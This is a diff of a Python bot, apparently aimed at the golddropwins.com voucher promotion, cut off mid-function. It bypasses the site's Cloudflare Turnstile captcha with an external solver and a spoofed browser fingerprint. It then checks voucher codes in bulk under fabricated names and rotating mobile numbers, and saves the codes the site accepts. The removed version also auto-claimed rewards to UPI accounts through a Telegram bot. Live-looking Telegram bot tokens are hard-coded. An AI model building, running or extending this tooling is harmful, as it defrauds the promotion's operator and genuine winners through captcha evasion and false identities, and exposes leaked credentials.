@@ -1,249 +1,55 @@
 #!/usr/bin/env python3
 """
-GoldDrop Voucher Checker + Manual OTP Autoclaim Bot
-- g (2)_2.py style cfsolve engine (_cfsolve_sem + presolve queues + stale purge + self-test)
-- Exact 12-char alphanumeric voucher code filter
-- Smart UPI handling & manual OTP claim
+GoldDrop Voucher Checker — FAST & RESILIENT EDITION (chris124567/cfsolve)
 """
-import os
-import re
-import sys
-import time
-import queue as _tq
-import shutil
-import subprocess
-import tempfile
-import threading
-import html
-import json
-import random
+import os, re, sys, time, io, shutil, subprocess, tempfile, threading, html, json, random, traceback
 from pathlib import Path
-from concurrent.futures import ThreadPoolExecutor, as_completed
+from concurrent.futures import ThreadPoolExecutor, as_completed, wait, FIRST_COMPLETED
+from collections import defaultdict, deque
+from datetime import datetime
 
 import curl_cffi
 from curl_cffi import requests as curl_requests
-import telebot
-from telebot import types
 
 # ═══════════════════════════════ CONFIG ═══════════════════════════════
-BASE = "https://www.golddropwins.com"
-SITE_KEY = "0x4AAAAAAFZEPtnpaQiiYVv4"
+BASE        = "https://www.golddropwins.com"
+SITE_KEY    = "0x4AAAAAAFZEPtnpaQiiYVv4"
 IMPERSONATE = "chrome124"
 
-TELEGRAM_TOKEN = os.environ.get(
-    "TELEGRAM_TOKEN",
-    "9210914281:AAFGCc9tu1SShpTP2iLaY1H0QxKdQpv6dRg",
-).strip()
-ADMIN_IDS = {7887708444}
-MAX_USER_UPIS = 10
+CFSOLVE_DIR         = os.environ.get("CFSOLVE_DIR", "/home/ubuntu/cfsolve").strip()
+CFSOLVE_BIN         = os.environ.get("CFSOLVE_BIN", "").strip()
+CFSOLVE_FINGERPRINT = os.environ.get("CFSOLVE_FINGERPRINT", "").strip()
+CFSOLVE_PROXY       = os.environ.get("CFSOLVE_PROXY", "").strip()
 
-# ═══════════════════════════════ WORKER CONFIG ═══════════════════════════════
-PARALLEL_COUPONS = int(os.environ.get("PARALLEL_COUPONS", "5"))
-CHECK_TIMEOUT = 20
-MOBILE_COOLDOWN_SECS = 180
-MOBILE_FAIL_THRESHOLD = 5
-FORWARD_DEBOUNCE_SECS = 1.2
+TELEGRAM_TOKEN = "8726532076:AAEdwCO1nbwtIiX71T4j0JHJxXlgArtsoPI"
+ADMIN_IDS = [7887708444]
 
-# ═══════════════════════════════ CFSOLVE (g (2)_2.py STYLE) ═══════════════════════════════
-CFSOLVE_BIN = os.environ.get("CFSOLVE_BIN", "/home/ubuntu/cfsolve/target/release/challenge").strip()
-CFSOLVE_FINGERPRINT = os.environ.get("CFSOLVE_FINGERPRINT", "/home/ubuntu/cfsolve/profiles/safari-26-ios.json").strip()
-CFSOLVE_LOGIN_URL = f"{BASE}/login"
-CFSOLVE_BOOKING_URL = f"{BASE}/booking"
-CFSOLVE_SITEKEY = SITE_KEY
+# ═══════════════════════════════ SPEED & RELIABILITY SETTINGS ═══════════════════════════════
+MAX_WORKERS              = 2
+CFSOLVE_CONCURRENCY      = 2
+BULK_PARALLEL            = 3
+MAX_BULK_SIZE            = 10000
 
-MAX_CFSOLVE_PROCS = int(os.environ.get("MAX_CFSOLVE_PROCS", "8"))
-PRESOLVE_WORKERS = int(os.environ.get("PRESOLVE_WORKERS", "6"))
-TOKEN_MAX_AGE = 120
-PURGE_INTERVAL = 30
+CHECK_TIMEOUT            = 35
+TURNSTILE_TIMEOUT        = 110
+TURNSTILE_RETRIES        = 3
+CHECK_ATTEMPTS_PER_PASS  = 2
+ERROR_RETRY_PASSES       = 1
+INTER_REQUEST_DELAY      = (0.8, 2.0)
+MOBILE_COOLDOWN_SECS     = 180
+MOBILE_FAIL_THRESHOLD    = 5
 
-_cfsolve_sem = threading.Semaphore(MAX_CFSOLVE_PROCS)
-_token_queues = {
-    "login": _tq.Queue(maxsize=8),
-    "booking": _tq.Queue(maxsize=4),
-}
-_presolve_stop = threading.Event()
+RATE_LIMIT_PER_USER_PER_MIN = 120
+RATE_LIMIT_BULK_PER_MIN     = 1200
+MAX_PENDING_PER_USER        = 200
 
-
-def _resolve_cfsolve_bin() -> str | None:
-    candidates = [
-        CFSOLVE_BIN,
-        "/usr/local/bin/cfsolve",
-        "/app/cfsolve",
-        "/home/ubuntu/cfsolve/target/release/challenge",
-        "/home/ubuntu/cfsolve/target/release/cfsolve",
-        "cfsolve",
-    ]
-    for c in candidates:
-        if not c:
-            continue
-        if os.path.isabs(c):
-            if os.path.exists(c):
-                return c
-        else:
-            found = shutil.which(c)
-            if found:
-                return found
-    return None
-
-
-def cfsolve_turnstile(url: str, sitekey: str | None = None, timeout: int = 100) -> str | None:
-    bin_path = _resolve_cfsolve_bin()
-    if not bin_path:
-        print(f"[cfsolve] binary not found: {CFSOLVE_BIN}", flush=True)
-        return None
-
-    work_dir = tempfile.mkdtemp(prefix="cfsolve-")
-    cwd_dir = None
-    fp_path = None
-
-    if CFSOLVE_FINGERPRINT and os.path.exists(CFSOLVE_FINGERPRINT):
-        fp_resolved = Path(CFSOLVE_FINGERPRINT).resolve()
-        fp_path = str(fp_resolved)
-        cwd_dir = str(fp_resolved.parent.parent) if fp_resolved.parent.name == "profiles" else str(fp_resolved.parent)
-
-    try:
-        cmd = [
-            bin_path,
-            "--page", url,
-            work_dir,
-            "--solve",
-        ]
-        if fp_path:
-            cmd.extend(["--fingerprint", fp_path])
-        if sitekey:
-            cmd.extend(["--sitekey", sitekey, "--blank-page"])
-
-        with _cfsolve_sem:
-            result = subprocess.run(
-                cmd,
-                cwd=cwd_dir,
-                capture_output=True,
-                text=True,
-                timeout=timeout,
-            )
-        if result.returncode != 0:
-            err_msg = (result.stderr or result.stdout or "").strip().splitlines()
-            print(f"[cfsolve] failed rc={result.returncode}: {' | '.join(err_msg[-2:])[-240:]}", flush=True)
-            return None
-
-        token = (result.stdout or "").strip()
-        if token:
-            lines = [ln.strip() for ln in token.splitlines() if ln.strip()]
-            clean_tok = lines[-1] if lines else ""
-            if clean_tok:
-                print(f"[cfsolve] ✅ token len={len(clean_tok)}", flush=True)
-                return clean_tok
-        return None
-    except subprocess.TimeoutExpired:
-        print(f"[cfsolve] timeout ({timeout}s)", flush=True)
-        return None
-    except Exception as e:
-        print(f"[cfsolve] exception: {e}", flush=True)
-        return None
-    finally:
-        shutil.rmtree(work_dir, ignore_errors=True)
-
-
-def _purge_stale_tokens(key: str) -> int:
-    q = _token_queues[key]
-    drained = []
-    while True:
-        try:
-            drained.append(q.get_nowait())
-        except _tq.Empty:
-            break
-    if not drained:
-        return 0
-    now = time.time()
-    fresh = [(t, ts) for t, ts in drained if now - ts <= TOKEN_MAX_AGE]
-    for item in fresh:
-        try:
-            q.put_nowait(item)
-        except _tq.Full:
-            break
-    return len(drained) - len(fresh)
-
-
-def _page_url_for_key(key: str) -> str:
-    return CFSOLVE_BOOKING_URL if key == "booking" else CFSOLVE_LOGIN_URL
-
-
-def _presolve_worker(key: str):
-    q, last_purge = _token_queues[key], 0.0
-    page_url = _page_url_for_key(key)
-    while not _presolve_stop.is_set():
-        now = time.time()
-        if now - last_purge >= PURGE_INTERVAL:
-            n = _purge_stale_tokens(key)
-            if n > 0:
-                print(f"[presolve:{key}] purged {n} stale token(s)", flush=True)
-            last_purge = now
-        if q.full():
-            time.sleep(0.3)
-            continue
-        try:
-            tok = cfsolve_turnstile(page_url, CFSOLVE_SITEKEY, timeout=60)
-            if tok:
-                try:
-                    q.put_nowait((tok, time.time()))
-                    print(f"[presolve:{key}] +1 token (qsize={q.qsize()})", flush=True)
-                except _tq.Full:
-                    pass
-        except Exception as e:
-            print(f"[presolve:{key}] err: {e}", flush=True)
-            time.sleep(1)
-        time.sleep(0.05)
-
-
-def start_presolve_workers():
-    for i in range(PRESOLVE_WORKERS):
-        threading.Thread(
-            target=_presolve_worker,
-            args=("login",),
-            daemon=True,
-            name=f"presolve-login-{i}",
-        ).start()
-    for i in range(2):
-        threading.Thread(
-            target=_presolve_worker,
-            args=("booking",),
-            daemon=True,
-            name=f"presolve-booking-{i}",
-        ).start()
-    print(f"✅ {PRESOLVE_WORKERS} login + 2 booking Pre-solve workers started", flush=True)
-
-
-def fast_solve(key: str = "login", timeout: int = 90) -> str | None:
-    q = _token_queues.get(key)
-    if q is not None:
-        while True:
-            try:
-                item = q.get_nowait()
-            except _tq.Empty:
-                break
-            if isinstance(item, tuple) and len(item) == 2:
-                token, ts = item
-                age = time.time() - ts
-                if age > TOKEN_MAX_AGE:
-                    print(f"[fast_solve:{key}] ⏰ stale age={age:.0f}s — discard", flush=True)
-                    continue
-                tag = "⚠️ STALE" if age > 90 else "⚡ cache HIT"
-                print(f"[fast_solve:{key}] {tag} age={age:.1f}s", flush=True)
-                return token
-    print(f"[fast_solve:{key}] ⚠ cache MISS — solving direct", flush=True)
-    return cfsolve_turnstile(_page_url_for_key(key), CFSOLVE_SITEKEY, timeout=timeout)
-
-
-def solve_captcha_with_cfsolve(key: str = "login") -> str | None:
-    return fast_solve(key)
-
-# ═══════════════════════════════ FILES & STATE ═══════════════════════════════
-ALL_VALID_FILE = "all_valid_codes.txt"
-USER_DATA_DIR = Path("user_data")
-USER_DATA_DIR.mkdir(exist_ok=True)
-
-MOBILES_FILE = "mobiles.txt"
-NAMES_FILE = "names.txt"
+# ═══════════════════════════════ FILES ═══════════════════════════════
+VALID_FILE     = "valid_vouchers.txt"
+ERRORS_FILE    = "unresolved_errors.txt"
+RESULTS_FILE   = "results.txt"
+PROGRESS_FILE  = "progress.json"
+MOBILES_FILE   = "mobiles.txt"
+NAMES_FILE     = "names.txt"
 
 DEFAULT_MOBILES = [
     "9887395836", "9876543210", "9876543211", "9876543212", "9876543213",
@@ -254,270 +60,324 @@ DEFAULT_NAMES = [
     "Vikram Reddy", "Sneha Iyer", "Arjun Nair", "Divya Gupta", "Karan Mehta",
 ]
 
-orchestrator_pool = ThreadPoolExecutor(max_workers=6)
-check_worker_pool = ThreadPoolExecutor(max_workers=max(1, PARALLEL_COUPONS))
+# ═══════════════════════════════ GLOBAL STATE ═══════════════════════════════
+CFSOLVE_SEM = threading.Semaphore(CFSOLVE_CONCURRENCY)
+executor = ThreadPoolExecutor(max_workers=MAX_WORKERS)
 
-STATE_LOCK = threading.Lock()
-file_lock = threading.Lock()
+STATE_LOCK          = threading.Lock()
+valid_file_lock     = threading.Lock()
+progress_lock       = threading.Lock()
 
-user_sessions = {}
-stop_bulk_users = set()
-mobile_stats = {}
-all_valid_set = set()
+stats = {"total": 0, "valid": 0, "dead": 0, "error": 0}
+users_seen = set()
+pending_per_user = defaultdict(int)
+user_request_times = defaultdict(deque)
+user_bulk_request_times = defaultdict(deque)
 
-_pending_batches = {}
-_pending_lock = threading.Lock()
+confirmed_valid  = set()
+confirmed_dead   = {}
+admin_alerted    = set()
+saved_valid      = set()
+progress         = {}
+known_admins     = set(ADMIN_IDS)
 
+mobile_stats     = defaultdict(lambda: {"fail": 0, "success": 0, "last_fail": 0.0})
+_consecutive_net_errors = 0
 
-def _user_dir(uid: int) -> Path:
-    d = USER_DATA_DIR / str(uid)
-    d.mkdir(parents=True, exist_ok=True)
-    return d
-
-
-def _user_upi_file(uid: int) -> Path:
-    return _user_dir(uid) / "upis.json"
-
-
-def _user_valid_file(uid: int) -> Path:
-    return _user_dir(uid) / "valid.txt"
-
-
-def get_user_valid_codes(uid: int) -> list[str]:
-    p = _user_valid_file(uid)
-    if not p.exists():
-        return []
-    try:
-        out = []
-        seen = set()
-        for ln in p.read_text(encoding="utf-8", errors="ignore").splitlines():
-            c = ln.strip().upper()
-            if c and c not in seen:
-                seen.add(c)
-                out.append(c)
-        return out
-    except Exception:
-        return []
-
-
-def get_user_upis(uid: int) -> list[str]:
-    p = _user_upi_file(uid)
-    if not p.exists():
-        return []
-    try:
-        data = json.loads(p.read_text(encoding="utf-8"))
-        if isinstance(data, list):
-            return [str(x).strip() for x in data if str(x).strip()][:MAX_USER_UPIS]
-    except Exception:
-        pass
-    return []
-
-
-def save_user_upis(uid: int, upis: list[str], append_existing: bool = False):
-    with file_lock:
-        clean = []
-        seen = set()
-        if append_existing:
-            p = _user_upi_file(uid)
-            if p.exists():
-                try:
-                    existing = json.loads(p.read_text(encoding="utf-8"))
-                    if isinstance(existing, list):
-                        for u in existing:
-                            u_clean = str(u).strip()
-                            if u_clean and u_clean.lower() not in seen:
-                                seen.add(u_clean.lower())
-                                clean.append(u_clean)
-                except Exception:
-                    pass
-        for u in upis:
-            u_clean = u.strip()
-            if u_clean and u_clean.lower() not in seen:
-                seen.add(u_clean.lower())
-                clean.append(u_clean)
-            if len(clean) >= MAX_USER_UPIS:
-                break
-        _user_upi_file(uid).write_text(
-            json.dumps(clean[:MAX_USER_UPIS], indent=2, ensure_ascii=False),
-            encoding="utf-8",
-        )
-
-
-def remove_user_upi(uid: int, upi_to_remove: str):
-    target = upi_to_remove.strip().lower()
-    cur = get_user_upis(uid)
-    updated = [u for u in cur if u.strip().lower() != target]
-    save_user_upis(uid, updated, append_existing=False)
-
-
-def is_valid_upi_format(upi: str) -> bool:
-    return bool(re.fullmatch(r"[A-Za-z0-9._-]{2,64}@[A-Za-z0-9.-]{2,64}", upi.strip()))
-
-
-def record_valid_code(uid: int, voucher: str):
-    code = (voucher or "").strip().upper()
-    if not code:
-        return
-    with file_lock:
-        u_file = _user_valid_file(uid)
-        existing_u = set()
-        if u_file.exists():
-            existing_u = {
-                ln.strip().upper()
-                for ln in u_file.read_text(encoding="utf-8", errors="ignore").splitlines()
-                if ln.strip()
-            }
-        if code not in existing_u:
-            with open(u_file, "a", encoding="utf-8") as f:
-                f.write(f"{code}\n")
-
-        g_file = Path(ALL_VALID_FILE)
-        existing_g = set()
-        if g_file.exists():
-            existing_g = {
-                ln.strip().upper()
-                for ln in g_file.read_text(encoding="utf-8", errors="ignore").splitlines()
-                if ln.strip()
-            }
-        if code not in existing_g:
-            with open(g_file, "a", encoding="utf-8") as f:
-                f.write(f"{code}\n")
-        all_valid_set.update(existing_g)
-        all_valid_set.add(code)
-
-
-def get_all_valid_codes_list() -> list[str]:
-    with file_lock:
-        codes = []
-        seen = set()
-        g_file = Path(ALL_VALID_FILE)
-        if g_file.exists():
-            for ln in g_file.read_text(encoding="utf-8", errors="ignore").splitlines():
-                c = ln.strip().upper()
-                if c and c not in seen:
-                    seen.add(c)
-                    codes.append(c)
-        for p in USER_DATA_DIR.glob("*/valid.txt"):
-            for ln in p.read_text(encoding="utf-8", errors="ignore").splitlines():
-                c = ln.strip().upper()
-                if c and c not in seen:
-                    seen.add(c)
-                    codes.append(c)
-        return codes
-
-
-def load_mobile_pool() -> list[str]:
+# ═══════════════════════════════ POOLS ═══════════════════════════════
+def load_mobile_pool():
+    pool = []
     if Path(MOBILES_FILE).exists():
-        pool = [
-            ln.strip()
-            for ln in Path(MOBILES_FILE).read_text(encoding="utf-8", errors="ignore").splitlines()
-            if re.fullmatch(r"[6-9]\d{9}", ln.strip())
-        ]
-        if pool:
-            return pool
-    return list(DEFAULT_MOBILES)
+        for line in Path(MOBILES_FILE).read_text(encoding="utf-8").splitlines():
+            m = line.strip()
+            if re.fullmatch(r'[6-9]\d{9}', m):
+                pool.append(m)
+    if not pool:
+        pool = list(DEFAULT_MOBILES)
+    print(f"[mobiles] {len(pool)} mobiles in pool", flush=True)
+    return pool
 
-
-def load_name_pool() -> list[str]:
+def load_name_pool():
+    pool = []
     if Path(NAMES_FILE).exists():
-        pool = [
-            ln.strip()
-            for ln in Path(NAMES_FILE).read_text(encoding="utf-8", errors="ignore").splitlines()
-            if ln.strip()
-        ]
-        if pool:
-            return pool
-    return list(DEFAULT_NAMES)
-
+        pool = [ln.strip() for ln in Path(NAMES_FILE).read_text().splitlines() if ln.strip()]
+    if not pool:
+        pool = list(DEFAULT_NAMES)
+    print(f"[names] {len(pool)} names in pool", flush=True)
+    return pool
 
 MOBILES_POOL = load_mobile_pool()
-NAMES_POOL = load_name_pool()
+NAMES_POOL   = load_name_pool()
 
-# ═══════════════════════════════ STRICT 12-CHAR CODE EXTRACTION ═══════════════════════════════
-def is_valid_12char_voucher(code: str) -> bool:
-    c = (code or "").strip().upper()
-    if len(c) != 12:
-        return False
-    if not re.fullmatch(r"[A-Z0-9]{12}", c):
-        return False
-    return any(ch.isalpha() for ch in c) and any(ch.isdigit() for ch in c)
-
-
-def extract_codes_flexible(text: str) -> list[str]:
-    if not text:
-        return []
-    found = []
-    seen = set()
-
-    for tok in re.findall(r"(?<![A-Z0-9])([A-Za-z0-9]{12})(?![A-Za-z0-9])", text):
-        cand = tok.upper()
-        if is_valid_12char_voucher(cand) and cand not in seen:
-            seen.add(cand)
-            found.append(cand)
-
-    return found
-
-# ═══════════════════════════════ SITE CALLS ═══════════════════════════════
-def submit_login(s, voucher, name, mobile, captcha_token):
-    mp = curl_cffi.CurlMime()
-    mp.addpart(name="vouchercode", data=voucher.encode(), content_type="text/plain")
-    mp.addpart(name="name", data=name.encode(), content_type="text/plain")
-    mp.addpart(name="mobile", data=mobile.encode(), content_type="text/plain")
-    mp.addpart(name="terms", data=b"on", content_type="text/plain")
-    mp.addpart(name="st_time", data=b"22", content_type="text/plain")
-    if captcha_token:
-        mp.addpart(name="cf-turnstile-response", data=captcha_token.encode(), content_type="text/plain")
+# ═══════════════════════════════ FILE PERSISTENCE ═══════════════════════════════
+def load_saved_valid():
     try:
-        return s.post(
-            f"{BASE}/login",
-            multipart=mp,
-            headers={"origin": BASE, "referer": f"{BASE}/"},
-            allow_redirects=False,
-            timeout=CHECK_TIMEOUT,
+        if Path(VALID_FILE).exists():
+            for line in Path(VALID_FILE).read_text(encoding="utf-8", errors="ignore").splitlines():
+                v = line.strip().upper()
+                if v and re.fullmatch(r'[A-Z0-9]{6,20}', v):
+                    saved_valid.add(v)
+            print(f"[valid] loaded {len(saved_valid)} existing VALID", flush=True)
+    except Exception as e:
+        print(f"[load valid fail] {e}", flush=True)
+
+def save_valid_voucher(voucher):
+    voucher = (voucher or "").strip().upper()
+    if not voucher:
+        return False
+    with valid_file_lock:
+        if voucher in saved_valid:
+            return False
+        try:
+            with open(VALID_FILE, "a", encoding="utf-8") as f:
+                f.write(f"{voucher}\n")
+                f.flush()
+                try: os.fsync(f.fileno())
+                except Exception: pass
+            saved_valid.add(voucher)
+            print(f"   💾 VALID → {VALID_FILE}: {voucher}", flush=True)
+            return True
+        except Exception as e:
+            print(f"[save valid fail] {e}", flush=True)
+            return False
+
+def load_progress():
+    global progress
+    if Path(PROGRESS_FILE).exists():
+        try:
+            progress = json.loads(Path(PROGRESS_FILE).read_text(encoding="utf-8"))
+            print(f"[progress] loaded {len(progress)} historical records (live re-check enabled)", flush=True)
+        except Exception as e:
+            print(f"[progress load fail] {e}", flush=True)
+            progress = {}
+
+def save_progress(voucher, result, info):
+    with progress_lock:
+        progress[voucher] = {
+            "result": result,
+            "info": info,
+            "ts": int(time.time()),
+        }
+        tmp = PROGRESS_FILE + ".tmp"
+        try:
+            Path(tmp).write_text(
+                json.dumps(progress, indent=2, ensure_ascii=False),
+                encoding="utf-8")
+            os.replace(tmp, PROGRESS_FILE)
+        except Exception as e:
+            print(f"[progress save fail] {e}", flush=True)
+
+# ═══════════════════════════════ TURNSTILE SOLVER (chris124567/cfsolve) ═══════════════════════════════
+def _resolve_cfsolve_bin():
+    candidates = [
+        CFSOLVE_BIN,
+        os.path.join(CFSOLVE_DIR, "target", "release", "challenge") if CFSOLVE_DIR else "",
+        os.path.join(CFSOLVE_DIR, "target", "release", "cfsolve") if CFSOLVE_DIR else "",
+        os.path.join(CFSOLVE_DIR, "cfsolve") if CFSOLVE_DIR else "",
+        "/home/ubuntu/cfsolve/target/release/challenge",
+        "/home/ubuntu/cfsolve/target/release/cfsolve",
+        "/usr/local/bin/challenge",
+        "/usr/local/bin/cfsolve",
+        "./target/release/challenge",
+        "challenge",
+        "cfsolve",
+    ]
+    for c in candidates:
+        if not c:
+            continue
+        if os.path.isabs(c) and os.path.exists(c) and os.access(c, os.X_OK):
+            return c
+        if os.path.exists(c) and os.access(c, os.X_OK):
+            return os.path.abspath(c)
+        found = shutil.which(c)
+        if found:
+            return found
+    return None
+
+def _resolve_profile_path():
+    candidates = [
+        CFSOLVE_FINGERPRINT,
+        os.path.join(CFSOLVE_DIR, "profiles", "safari-26-ios.json") if CFSOLVE_DIR else "",
+        "/home/ubuntu/cfsolve/profiles/safari-26-ios.json",
+        "./profiles/safari-26-ios.json",
+    ]
+    for p in candidates:
+        if p and os.path.exists(p):
+            return str(Path(p).resolve())
+    search_dirs = [d for d in [CFSOLVE_DIR, "/home/ubuntu/cfsolve", "."] if d and os.path.isdir(d)]
+    for base_d in search_dirs:
+        prof_dir = Path(base_d) / "profiles"
+        if prof_dir.is_dir():
+            for jf in sorted(prof_dir.glob("*.json")):
+                return str(jf.resolve())
+    return None
+
+def _extract_token_from_stdout(stdout_text):
+    if not stdout_text:
+        return None
+    lines = [ln.strip() for ln in stdout_text.splitlines() if ln.strip()]
+    for ln in reversed(lines):
+        if ln.startswith(("[", "Warning:", "Error:", "Fetched ", "Merged ", "Built ")):
+            continue
+        if len(ln) > 20 and " " not in ln:
+            return ln
+    return lines[-1] if lines and len(lines[-1]) > 20 else None
+
+def cfsolve_turnstile(url, sitekey=None, timeout=TURNSTILE_TIMEOUT):
+    bin_path = _resolve_cfsolve_bin()
+    if not bin_path:
+        print(f"   [cfsolve] ❌ binary not found (dir={CFSOLVE_DIR})", flush=True)
+        return None
+
+    profile_path = _resolve_profile_path()
+    if not profile_path:
+        print(f"   [cfsolve] ❌ profile JSON not found (dir={CFSOLVE_DIR})", flush=True)
+        return None
+
+    # cfsolve requires output dir to be empty or not exist yet
+    parent_tmp = tempfile.mkdtemp(prefix="cfsolve-run-")
+    work_dir = os.path.join(parent_tmp, "out")
+    cwd_dir = CFSOLVE_DIR if (CFSOLVE_DIR and os.path.isdir(CFSOLVE_DIR)) else str(Path(profile_path).parent.parent)
+
+    try:
+        cmd = [
+            bin_path,
+            "--page", url,
+            work_dir,
+            "--solve",
+            "--fingerprint", profile_path,
+        ]
+        if sitekey:
+            cmd.extend(["--sitekey", sitekey, "--blank-page"])
+        if CFSOLVE_PROXY:
+            cmd.extend(["--proxy", CFSOLVE_PROXY])
+
+        r = subprocess.run(
+            cmd,
+            cwd=cwd_dir,
+            capture_output=True,
+            text=True,
+            timeout=timeout,
         )
+        if r.returncode != 0:
+            full_out = (r.stdout or "").strip()
+            full_err = (r.stderr or "").strip()
+            print(
+                f"   [cfsolve] rc={r.returncode} cwd={cwd_dir} profile={profile_path}\n"
+                f"   [cfsolve] STDOUT:\n{full_out[-2000:]}\n"
+                f"   [cfsolve] STDERR:\n{full_err[-2000:]}",
+                flush=True,
+            )
+            return None
+
+        tok = _extract_token_from_stdout(r.stdout or "")
+        if tok:
+            print(f"   [cfsolve] ✅ token len={len(tok)}", flush=True)
+            return tok
+
+        print(f"   [cfsolve] ⚠️ no valid token in stdout: {(r.stdout or '')[-500:]!r}", flush=True)
+        return None
+    except subprocess.TimeoutExpired:
+        print(f"   [cfsolve] ⏱ timeout {timeout}s", flush=True)
+        return None
+    except Exception as e:
+        print(f"   [cfsolve] ❌ {e}", flush=True)
+        return None
+    finally:
+        shutil.rmtree(parent_tmp, ignore_errors=True)
+
+def solve_turnstile_with_retries():
+    for attempt in range(1, TURNSTILE_RETRIES + 1):
+        with CFSOLVE_SEM:
+            token = cfsolve_turnstile(url=f"{BASE}/login", sitekey=SITE_KEY)
+        if token:
+            return token
+        if attempt < TURNSTILE_RETRIES:
+            wait = min(1.5 * attempt, 5) + random.uniform(0, 0.8)
+            print(f"   [turnstile] attempt {attempt}/{TURNSTILE_RETRIES} failed, "
+                  f"retry in {wait:.1f}s", flush=True)
+            time.sleep(wait)
+    return None
+
+# ═══════════════════════════════ VOUCHER EXTRACTION ═══════════════════════════════
+def extract_voucher(text):
+    if not text:
+        return None
+    text = text.strip()
+    patterns = [
+        r'Success!?\s*Your\s*Reward\s*Code\s*is\s*[:#]?\s*([A-Z0-9]{6,20})',
+        r'Tap\s*to\s*copy\s*[:\-]?\s*\n?\s*([A-Z0-9]{6,20})',
+        r'Reward\s*Code\s*[:\-]?\s*([A-Z0-9]{6,20})',
+        r'Voucher\s*Code\s*[:\-]?\s*([A-Z0-9]{6,20})',
+        r'Winning\s*Code\s*[:\-]?\s*([A-Z0-9]{6,20})',
+    ]
+    for p in patterns:
+        m = re.search(p, text, re.I)
+        if m:
+            return m.group(1).upper()
+    if re.fullmatch(r'[A-Z0-9]{6,20}', text, re.I):
+        return text.upper()
+    for line in text.splitlines():
+        line = line.strip()
+        if re.fullmatch(r'[A-Z0-9]{8,20}', line, re.I):
+            return line.upper()
+    for cand in re.findall(r'\b([A-Z0-9]{8,20})\b', text):
+        if any(c.isalpha() for c in cand) and any(c.isdigit() for c in cand):
+            return cand.upper()
+    return None
+
+# ═══════════════════════════════ SITE HELPERS ═══════════════════════════════
+def warm_session(s):
+    try:
+        s.get(f"{BASE}/", headers={"referer": BASE},
+              timeout=CHECK_TIMEOUT, allow_redirects=True)
+    except Exception:
+        pass
+
+def submit_login(s, voucher, name, mobile, token):
+    mp = curl_cffi.CurlMime()
+    mp.addpart(name="vouchercode",           data=voucher.encode(), content_type="text/plain")
+    mp.addpart(name="name",                  data=name.encode(),    content_type="text/plain")
+    mp.addpart(name="mobile",                data=mobile.encode(),  content_type="text/plain")
+    mp.addpart(name="terms",                 data=b"on",            content_type="text/plain")
+    mp.addpart(name="st_time",               data=b"22",            content_type="text/plain")
+    mp.addpart(name="cf-turnstile-response", data=token.encode(),   content_type="text/plain")
+    try:
+        return s.post(f"{BASE}/login", multipart=mp,
+                      headers={"origin": BASE, "referer": f"{BASE}/"},
+                      allow_redirects=False, timeout=CHECK_TIMEOUT)
     finally:
         mp.close()
 
-
-def extract_error_hints(page_html: str) -> str:
-    if not page_html:
-        return ""
+def extract_error(page):
     msgs = re.findall(
         r'<div[^>]*class="[^"]*(?:alert|error|danger|invalid)[^"]*"[^>]*>(.*?)</div>',
-        page_html,
-        re.S | re.I,
-    )
-    clean = [re.sub(r"<[^>]+>", "", m).strip() for m in msgs]
+        page, re.S | re.I)
+    clean = [re.sub(r'<[^>]+>', '', m).strip() for m in msgs]
     clean = [m for m in clean if m and len(m) < 300]
-    low = page_html.lower()
     hints = []
-    for kw in [
-        "invalid voucher", "already used", "already registered",
-        "invalid mobile", "verification failed", "expired",
-        "invalid winning code", "correct winning code",
-        "already redeemed", "voucher not found", "invalid code",
-        "mobile number is already", "already claimed", "already taken",
-        "upi limit", "limit exceeded", "invalid upi",
-    ]:
+    low = page.lower()
+    for kw in ["invalid voucher", "already used", "already registered",
+               "invalid mobile", "verification failed", "expired",
+               "invalid winning code", "correct winning code",
+               "already redeemed", "voucher not found", "invalid code",
+               "mobile number is already", "mobile already"]:
         if kw in low:
             hints.append(kw)
-    return (" ".join(clean) + " " + " ".join(hints)).lower()
+    return {"messages": list(set(clean))[:5], "hints": hints,
+            "raw_len": len(page)}
 
-
-def diagnose_redirect(s, location, referer=f"{BASE}/login"):
+def diagnose_redirect(s, location):
     try:
-        target = (
-            location
-            if location.startswith("http")
-            else (f"{BASE}{location}" if location.startswith("/") else f"{BASE}/")
-        )
-        r = s.get(target, headers={"referer": referer}, timeout=CHECK_TIMEOUT)
-        return extract_error_hints(r.text)
-    except Exception:
-        return ""
+        r = s.get(location, headers={"referer": f"{BASE}/login"},
+                  timeout=CHECK_TIMEOUT)
+        return extract_error(r.text)
+    except Exception as e:
+        print(f"   [diag] {e}", flush=True)
+        return None
 
-
-VOUCHER_DEAD_KEYWORDS = [
+# ═══════════════════════════════ CHECK LOGIC ═══════════════════════════════
+VOUCHER_DEAD = [
     "winning code is already registered", "code is already registered",
     "code already registered", "voucher is already registered",
     "voucher already registered", "voucher already used",
@@ -525,624 +385,655 @@ VOUCHER_DEAD_KEYWORDS = [
     "invalid voucher", "invalid winning code", "correct winning code",
     "voucher expired", "code expired", "voucher not found",
     "code not found", "already redeemed", "already used", "invalid code",
+    "not a valid", "not valid",
+]
+MOBILE_CONFLICT_HINTS = [
+    "mobile number is already", "mobile already registered",
+    "mobile is already", "already registered mobile",
+    "this mobile is registered", "mobile already participated",
 ]
 
+def _mark_mobile_result(mobile, ok):
+    with STATE_LOCK:
+        st = mobile_stats[mobile]
+        if ok:
+            st["success"] += 1
+            st["fail"] = 0
+        else:
+            st["fail"] += 1
+            st["last_fail"] = time.time()
 
-def _pick_mobile(exclude: set):
+def _pick_mobile(exclude=None):
+    exclude = exclude or set()
     now = time.time()
     candidates = []
     for m in MOBILES_POOL:
         if m in exclude:
             continue
-        st = mobile_stats.get(m, {"fail": 0, "last_fail": 0.0})
-        if st["fail"] >= MOBILE_FAIL_THRESHOLD and (now - st["last_fail"]) < MOBILE_COOLDOWN_SECS:
+        st = mobile_stats[m]
+        if st["fail"] >= MOBILE_FAIL_THRESHOLD and \
+           (now - st["last_fail"]) < MOBILE_COOLDOWN_SECS:
             continue
         candidates.append(m)
     if not candidates:
-        candidates = [m for m in MOBILES_POOL if m not in exclude] or list(MOBILES_POOL)
-    return random.choice(candidates)
+        candidates = sorted(MOBILES_POOL,
+                            key=lambda m: mobile_stats[m]["last_fail"])
+        candidates = candidates[:1]
+    candidates.sort(key=lambda m: mobile_stats[m]["success"], reverse=True)
+    top = candidates[:3]
+    return random.choice(top)
 
+def _pick_name():
+    return random.choice(NAMES_POOL)
 
-def check_single_code(voucher: str):
-    code = voucher.strip().upper()
-    tried = set()
-    last_err = "check failed"
-
-    for _ in range(2):
-        mobile = _pick_mobile(tried)
-        tried.add(mobile)
-        name = random.choice(NAMES_POOL)
-        s = None
-        try:
-            s = curl_requests.Session(impersonate=IMPERSONATE)
